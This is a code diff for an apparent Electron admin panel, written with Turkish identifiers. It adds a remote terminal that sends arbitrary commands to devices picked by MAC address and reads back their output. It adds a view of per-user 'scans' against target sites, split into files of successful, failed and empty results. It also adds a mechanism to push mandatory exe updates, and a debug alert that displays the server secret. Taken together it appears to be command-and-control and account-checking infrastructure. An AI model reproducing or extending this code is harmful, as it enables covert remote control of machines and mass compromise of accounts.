+        const r = await fetch(`${HC_URL}/komut/liste?secret=${encodeURIComponent(HC_SECRET)}`, { headers: { 'ngrok-skip-browser-warning': '1' } });
+        const d = await r.json();
+        const cihaz = (d.cihazlar || []).find(c => c.mac === _termMac);
+        const el = document.getElementById('termDurum');
+        if (cihaz && cihaz.son_gorulme) {
+          const saniye = Math.floor((Date.now() - new Date(cihaz.son_gorulme)) / 1000);
+          if (saniye < 15) {
+            el.textContent = '● Online';
+            el.style.background = 'rgba(0,230,118,.1)';
+            el.style.color = 'var(--grn)';
+            el.style.borderColor = 'rgba(0,230,118,.2)';
+          } else {
+            el.textContent = `● ${saniye}s önce`;
+            el.style.background = 'rgba(255,204,0,.1)';
+            el.style.color = '#ffcc00';
+            el.style.borderColor = 'rgba(255,204,0,.2)';
+          }
+        } else {
+          el.textContent = '● Bağlı değil';
+          el.style.background = 'rgba(255,61,90,.1)';
+          el.style.color = 'var(--red)';
+          el.style.borderColor = 'rgba(255,61,90,.2)';
+        }
+      } catch (e) { }
+    }
+
+    async function termKomutGonder() {
+      const input = document.getElementById('termInput');
+      const cmd = input.value.trim();
+      if (!cmd || !_termMac) return;
+      input.value = '';
+
+      // Komutu ekrana yaz
+      _termYazdir(`\n<span style="color:var(--acc)">C:\\&gt;</span> <span style="color:#fff">${_escHtml(cmd)}</span>\n`, false);
+
+      try {
+        await fetch(`${HC_URL}/komut/gonder?secret=${encodeURIComponent(HC_SECRET)}`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json', 'X-HC-Secret': HC_SECRET, 'ngrok-skip-browser-warning': '1' },
+          body: JSON.stringify({ mac: _termMac, komut: cmd })
+        });
+        _termYazdir('<span style="color:var(--txt3);font-size:10px">⏳ Komut gönderildi, yanıt bekleniyor...</span>\n', false);
+      } catch (e) {
+        _termYazdir(`<span style="color:var(--red)">✗ Gönderilemedi: ${e.message}</span>\n`, false);
+      }
+      await _termDurumGuncelle();
+    }
+
+    async function _termSonucOku() {
+      if (!_termMac || !HC_URL) return;
+      try {
+        const r = await fetch(`${HC_URL}/komut/oku/${_termMac}?secret=${encodeURIComponent(HC_SECRET)}`, { headers: { 'ngrok-skip-browser-warning': '1' } });
+        const d = await r.json();
+        (d.sonuclar || []).forEach(s => {
+          if (_termGorulmusSonuclar.has(s.id)) return;
+          _termGorulmusSonuclar.add(s.id);
+          let html = '';
+          if (s.stdout) html += `<span style="color:#c8c8e8">${_escHtml(s.stdout)}</span>`;
+          if (s.stderr) html += `<span style="color:var(--red)">${_escHtml(s.stderr)}</span>`;
+          const rc = s.returncode;
+          const rcRenk = rc === 0 ? 'var(--grn)' : 'var(--red)';
+          html += `<span style="color:${rcRenk};font-size:10px">[Çıkış: ${rc}]</span>
+`;
+          _termYazdir(html, true);
+        });
+      } catch (e) { }
+      await _termDurumGuncelle();
+    }
+
+    function _termYazdir(html, scroll) {
+      const out = document.getElementById('termOutput');
+      // İlk placeholder'ı temizle
+      if (_termSatirSayisi === 0) out.innerHTML = '';
+      out.innerHTML += html;
+      _termSatirSayisi++;
+      if (scroll !== false) out.scrollTop = out.scrollHeight;
+    }
+
+    function termHizli(cmd) {
+      document.getElementById('termInput').value = cmd;
+      termKomutGonder();
+    }
+
+    function termTemizle() {
+      document.getElementById('termOutput').innerHTML = '';
+      _termSatirSayisi = 0;
+    }
+
+    function _escHtml(s) {
+      return String(s)
+        .replace(/&/g, '&amp;').replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+    }
+
+    // ── TARAMA FONKSİYONLARI ─────────────────────────────────
+    async function taramalariYukle() {
+
+      const el = document.getElementById('taramaListesi');
+      el.innerHTML = '<div style="color:var(--txt3);padding:20px">Yükleniyor...</div>';
+      const d = await hcGet('/admin/taramalar');
+      if (!d.ok) { el.innerHTML = '<div style="color:var(--red);padding:20px">Yüklenemedi</div>'; return; }
+
+      const taramalar = d.taramalar || {};
+      const tumListe = [];
+      for (const [kadi, liste] of Object.entries(taramalar)) {
+        for (const t of liste) tumListe.push({ ...t, kadi });
+      }
+      tumListe.sort((a, b) => new Date(b.tarih) - new Date(a.tarih));
+
+      if (!tumListe.length) {
+        el.innerHTML = '<div style="color:var(--txt3);padding:30px;text-align:center">🔍 Henüz tarama yok</div>';
+        return;
+      }
+
+      el.innerHTML = tumListe.map(t => {
+        const basariOran = t.toplam > 0 ? Math.round(t.basarili / t.toplam * 100) : 0;
+        const renkOran = basariOran > 20 ? 'var(--grn)' : basariOran > 0 ? '#ffcc00' : 'var(--txt3)';
+        return `
+    <div style="background:var(--bg2);border:1px solid var(--brd);border-radius:8px;padding:14px 16px;margin-bottom:8px;display:flex;align-items:center;gap:16px;flex-wrap:wrap">
+      <div style="flex:0 0 auto">
+        <div style="font-size:13px;font-weight:700;color:var(--acc)">${_escHtml(t.kadi)}</div>
+        <div style="font-size:10px;color:var(--txt3);margin-top:2px">${t.tarih}</div>
+        <div style="font-size:9px;color:var(--txt3)">${_escHtml(t.site_adi || '')}</div>
+      </div>
+      <div style="flex:1;min-width:180px">
+        <div style="font-size:10px;color:var(--txt3);margin-bottom:6px;word-break:break-all">${_escHtml(t.hedef || '-')}</div>
+        <div style="display:flex;gap:14px;font-size:12px">
+          <span style="color:var(--txt2)">📊 <b>${t.toplam}</b></span>
+          <span style="color:var(--grn)">✓ <b>${t.basarili}</b></span>
+          <span style="color:var(--red)">✗ <b>${t.hatali}</b></span>
+          <span style="color:#ffcc00">○ <b>${t.bos || 0}</b></span>
+        </div>
+      </div>
+      <div style="flex:0 0 55px;text-align:center">
+        <div style="font-size:20px;font-weight:800;color:${renkOran}">${basariOran}%</div>
+        <div style="font-size:9px;color:var(--txt3)">başarı</div>
+      </div>
+      <div style="flex:0 0 auto;display:flex;flex-direction:column;gap:4px">
+        <button class="btn btn-acc" style="font-size:10px;padding:4px 10px" onclick="taramaKaydet('${t.id}','${_escHtml(t.kadi)}','${_escHtml(t.site_adi || t.hedef || '')}','${t.tarih}')">💾 PC'ye Kaydet</button>
+        ${t.basarili > 0 ? `<button class="btn btn-grn" style="font-size:10px;padding:4px 10px" onclick="basariliGoster('${t.id}','${_escHtml(t.kadi)}')">✅ Başarılılar</button>` : ''}
+      </div>
+    </div>`;
+      }).join('');
+    }
+
+    async function taramaKaydet(taramaId, kadi, siteAdi, tarih) {
+      toast('Dosyalar indiriliyor...', 'info');
+      try {
+        // 3 txt'i Railway'den çek
+        const [bR, hR, boR] = await Promise.all([
+          hcGet(`/admin/tarama/dosya/${taramaId}/basarili.txt`),
+          hcGet(`/admin/tarama/dosya/${taramaId}/hatali.txt`),
+          hcGet(`/admin/tarama/dosya/${taramaId}/bos.txt`),
+        ]);
+
+        const dosyalar = {};
+        if (bR.icerik) dosyalar['basarili.txt'] = bR.icerik;
+        if (hR.icerik) dosyalar['hatali.txt'] = hR.icerik;
+        if (boR.icerik) dosyalar['bos.txt'] = boR.icerik;
+
+        if (!Object.keys(dosyalar).length) {
+          toast('Bu taramada kayıtlı dosya yok', 'err'); return;
+        }
+
+        // Electron üzerinden diske yaz
+        const r = await window.electron.taramaKaydet({ kadi, site_adi: siteAdi, tarih, dosyalar });
+        if (r.ok) {
+          toast(`✓ Kaydedildi: ${r.kaydedilenler.length} dosya`, 'ok');
+          // Klasörü aç
+          if (r.klasor) {
+            setTimeout(() => window.electron.klasorAc(r.klasor), 500);
+          }
+        } else {
+          toast('Kayıt hatası: ' + (r.hata || ''), 'err');
+        }
+      } catch (e) {
+        toast('Hata: ' + e.message, 'err');
+      }
+    }
+
+    async function basariliGoster(taramaId, kadi) {
+      document.getElementById('basariliKadi').textContent = `Kullanıcı: ${kadi} | ID: ${taramaId}`;
+      document.getElementById('basariliIcerik').value = 'Yükleniyor...';
+      ac('ovBasarili');
+      const d = await hcGet(`/admin/tarama/dosya/${taramaId}/basarili.txt`);
+      document.getElementById('basariliIcerik').value = d.ok ? (d.icerik || '(boş)') : 'Yüklenemedi';
+    }
+
+    function basariliKopyala() {
+      const txt = document.getElementById('basariliIcerik').value;
+      navigator.clipboard.writeText(txt).then(() => toast('Kopyalandı!', 'ok')).catch(() => { });
+    }
+
+    // ═══════════════════════════════════════
+    //  VERSİYON YÖNETİMİ
+    // ═══════════════════════════════════════
+    async function guncellemLogYukle() {
+      const r = await api('/admin/guncelleme-log');
+      const tbody = document.getElementById('guncelleLogBody');
+      if (!tbody) return;
+      if (!r || !r.ok || !r.log || r.log.length === 0) {
+        tbody.innerHTML = '<tr><td colspan="4" style="padding:16px;text-align:center;color:var(--txt3)">Henuz kayit yok</td></tr>';
+        return;
+      }
+      tbody.innerHTML = r.log.map(k => `
+        <tr style="border-bottom:1px solid var(--brd)">
+          <td style="padding:8px;color:var(--acc)">👤 ${k.kadi}</td>
+          <td style="padding:8px;color:var(--txt3)">v${k.eski_versiyon}</td>
+          <td style="padding:8px;color:var(--grn)">v${k.yeni_versiyon}</td>
+          <td style="padding:8px;color:var(--txt2)">${k.tarih}</td>
+        </tr>`).join('');
+    }
+
+    async function versiyonBilgisiYukle() {
+      const r = await api('/versiyon');
+      if (!r || !r.ok) return;
+      const mv = document.getElementById('vMevcut');
+      const vi = document.getElementById('vIndir');
+      const vz = document.getElementById('vZorunlu');
+      const vn = document.getElementById('vNotlar');
+      if (mv) mv.textContent = 'v' + (r.versiyon || '—');
+      if (vi) vi.innerHTML = r.indir_hazir
+        ? '<span style="color:var(--grn)">Hazir</span>'
+        : '<span style="color:var(--txt3)">Yok</span>';
+      if (vz) vz.innerHTML = r.zorunlu
+        ? '<span style="color:var(--red)">Zorunlu</span>'
+        : '<span style="color:var(--grn)">Istege Bagli</span>';
+      if (vn) vn.textContent = r.notlar || '—';
+      const yv = document.getElementById('yVer');
+      const yn = document.getElementById('yNotlar');
+      const yz = document.getElementById('yZorunlu');
+      if (yv) yv.value = r.versiyon || '';
+      if (yn) yn.value = r.notlar || '';
+      if (yz) yz.checked = r.zorunlu || false;
+    }
+
+    async function dataExeKullan() {
+      const btn = document.getElementById('dataExeBtn');
+      const msg = document.getElementById('dataExeMsg');
+      const indirLink = document.getElementById('dataExeIndir');
+      const urlInput = document.getElementById('yUrl');
+
+      btn.disabled = true;
+      btn.textContent = 'Kontrol ediliyor...';
+      msg.style.display = '';
+      msg.style.color = 'var(--yel)';
+      msg.textContent = 'Sunucuda data/guncelleme.exe aranıyor...';
+      indirLink.style.display = 'none';
+
+      // Sunucudan exe varlığını kontrol et
+      try {
+        const r = await api('/admin/exe-durum');
+        alert('URL: ' + HC_URL + ' | SECRET: ' + HC_SECRET + ' | Yanit: ' + JSON.stringify(r));
+        if (r && r.ok && r.mevcut) {
+          const indirUrl = `${HC_URL}/exe-indir?secret=${encodeURIComponent(HC_SECRET)}`;
+          if (urlInput) urlInput.value = indirUrl;
+          msg.style.color = 'var(--grn)';
+          msg.textContent = `✔ data/guncelleme.exe bulundu (${r.boyut_mb} MB) — İndirme linki otomatik ayarlandı!`;
+          indirLink.href = indirUrl;
+          indirLink.style.display = '';
+        } else {
+          msg.style.color = 'var(--red)';
+          msg.textContent = 'data/guncelleme.exe bulunamadı! Dosyayı hc-server/data/ klasörüne koyun.';
+        }
+      } catch (e) {
+        msg.style.color = 'var(--red)';
+        msg.textContent = 'Sunucuya bağlanılamadı.';
+      }
+      btn.disabled = false;
+      btn.textContent = '✔ data/guncelleme.exe Kullan';
+    }
+
+    function exeYukle() {
+      const input = document.getElementById('exeDosya');
+      const btn = document.getElementById('exeYukleBtn');
+      const msg = document.getElementById('exeYukleMsg');
+      const bar = document.getElementById('exeProgressBar');
+      const barFill = document.getElementById('exeProgressFill');
+
+      if (!input.files || !input.files[0]) {
+        msg.textContent = 'Once bir dosya sec!';
+        msg.style.color = 'var(--red)';
+        msg.style.display = '';
+        return;
+      }
+
+      const dosya = input.files[0];
+      const mb = (dosya.size / 1024 / 1024).toFixed(1);
+
+      btn.disabled = true;
+      btn.textContent = 'Yukleniyor...';
+      msg.textContent = `${mb} MB yukleniyor...`;
+      msg.style.color = 'var(--yel)';
+      msg.style.display = '';
+      bar.style.display = '';
+      barFill.style.width = '0%';
+      barFill.textContent = '%0';
+
+      const formData = new FormData();
+      formData.append('dosya', dosya);
+
+      const xhr = new XMLHttpRequest();
+
+      xhr.upload.onprogress = function (e) {
+        if (e.lengthComputable) {
+          const pct = Math.round((e.loaded / e.total) * 100);
+          barFill.style.width = pct + '%';
+          barFill.textContent = '%' + pct;
+          msg.textContent = `Yukleniyor: %${pct} (${(e.loaded / 1024 / 1024).toFixed(1)} / ${mb} MB)`;
+        }
+      };
+
+      xhr.onload = function () {
+        btn.disabled = false;
+        btn.textContent = 'Yukle';
+        try {
+          const r = JSON.parse(xhr.responseText);
+          if (r.ok) {
+            msg.textContent = r.mesaj + ' — Link otomatik ayarlandi!';
+            msg.style.color = 'var(--grn)';
+            barFill.style.background = 'var(--grn)';
+            document.getElementById('yUrl').value = `${HC_URL}/exe-indir`;
+          } else {
+            msg.textContent = 'Hata: ' + r.hata;
+            msg.style.color = 'var(--red)';
+            bar.style.display = 'none';
+          }
+        } catch (e) {
+          msg.textContent = 'Sunucu yaniti okunamadi.';
+          msg.style.color = 'var(--red)';
+          bar.style.display = 'none';
+        }
+      };
+
+      xhr.onerror = function () {
+        btn.disabled = false;
+        btn.textContent = 'Yukle';
+        msg.textContent = 'Baglanti hatasi! Sunucu calisiyor mu?';
+        msg.style.color = 'var(--red)';
+        bar.style.display = 'none';
+      };
+
+      xhr.open('POST', `${HC_URL}/admin/exe-yukle?secret=${encodeURIComponent(HC_SECRET)}`);
+      xhr.send(formData);
+    }
+
+    async function versiyonYayinla() {
+      const ver = document.getElementById('yVer').value.trim();
+      const url = document.getElementById('yUrl').value.trim();
+      const notlar = document.getElementById('yNotlar').value.trim();
+      const zorunlu = document.getElementById('yZorunlu').checked;
+      const errEl = document.getElementById('vErr');
+      const okEl = document.getElementById('vOk');
+      const btn = document.getElementById('yayinlaBtn');
+
+      errEl.style.display = 'none';
+      okEl.style.display = 'none';
+
+      if (!ver) { errEl.textContent = 'Versiyon numarasi gerekli!'; errEl.style.display = ''; return; }
+      // url zorunlu degil - sadece notlar degistirmek icin bos birakilabilir
+
+      btn.disabled = true;
+      btn.textContent = 'Yayinlaniyor...';
+      okEl.textContent = 'Sunucuya gonderiliyor...';
+      okEl.style.color = 'var(--yel)';
+      okEl.style.display = '';
+
+      const r = await api('/admin/versiyon-guncelle', 'POST', { versiyon: ver, exe_url: url, notlar, zorunlu });
+
+      btn.disabled = false;
+      btn.textContent = 'Yayinla';
+
+      if (r && r.ok) {
+        okEl.textContent = 'v' + ver + ' yayinlandi! Kullanicilar bir sonraki acilista bildirim alacak.';
+        okEl.style.color = 'var(--grn)';
+        okEl.style.display = '';
+        versiyonBilgisiYukle();
+      } else {
+        okEl.style.display = 'none';
+        errEl.textContent = 'Hata: ' + (r?.hata || 'Bilinmeyen hata');
+        errEl.style.display = '';
+      }
+    }
+
+  </script>
+
+</body>
+
+</html>
